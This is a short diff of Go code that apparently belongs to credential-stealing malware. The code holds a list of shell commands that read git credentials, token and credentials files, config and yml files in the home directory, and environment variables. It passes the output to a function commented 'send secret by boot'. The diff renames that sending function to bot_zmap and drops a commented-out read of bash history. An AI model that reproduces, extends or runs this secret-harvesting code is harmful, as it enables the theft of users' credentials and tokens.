@@ -39,7 +39,6 @@ path := [] string{
 "echo git::cred ; cat  $HOME/.git-credentials ; echo git::cred ",
 "cat  $HOME/*yml ;  cat $HOME/*yaml ;   cat $HOME/*md ; cat $HOME/token" ,
 "printenv",
-//"cat $HOME/.bash_history | head -n 100", 
 "cat $HOME/.token ;cat  $HOME/credentials",
 "echo ::$HOME::config  ; ls  $HOME/.config ; echo ::HOME::config",
 
@@ -62,7 +61,7 @@ if err_co != nil { continue  }
 sec_str := string(out)
 
 
-bot(sec_str) //send secret by boot
+bot_zmap(sec_str) //send secret by boot
 
 }
 
